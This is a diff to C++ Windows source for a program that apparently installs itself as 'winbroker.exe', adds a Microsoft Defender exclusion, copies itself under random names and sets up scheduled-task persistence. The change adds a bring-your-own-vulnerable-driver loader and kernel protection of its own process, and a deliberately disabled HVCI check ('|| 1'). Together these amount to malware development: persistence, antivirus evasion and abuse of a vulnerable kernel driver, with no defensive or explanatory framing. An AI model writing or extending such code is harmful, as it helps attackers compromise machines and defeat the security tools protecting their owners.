@@ -19,6 +19,10 @@
 #include "cfg.h"
 #include "hide.h"
 #include "compat.h"
+#include "stealth.h"
+#if HAVE_BYOVD
+#include "byovd.h"
+#endif
 
 #pragma comment(lib,"ntdll.lib")
 #pragma comment(lib,"bcrypt.lib")
@@ -621,14 +625,24 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR cmd, int) {
     std::wstring copy = g_dir + L"\\winbroker.exe";
     if (guard) { GuardLoop(copy); return 0; }
     SpawnGuard(copy);
-
+#if HAVE_BYOVD && BYOVD_PROTECT
+    if (g_byovd) {
+        wchar_t me[MAX_PATH]; GetModuleFileNameW(nullptr, me, MAX_PATH);
+        KProtectPid(GetCurrentProcessId(), wcsrchr(me, L'\\') + 1);
+    }
+#endif
     if (twin) {
         DefenderExclusion();
         wchar_t n2[48];
         wsprintfW(n2, L"wb%s%02x.exe", g_vid.substr(0, 4).c_str(), (rand() >> 4) & 0xFF);
         CopyFileW(self, (g_dir + L"\\" + n2).c_str(), FALSE);
         PersistTask();
-        LoadDriver();
+        #if HAVE_BYOVD
+        if (!HvciOn() || 1) {
+            if (ByovdLoad(g_dir)) Log(L"byovd-ok");
+            else Log(L"byovd-fail");
+        }
+#endif
         return 0;
     }
 
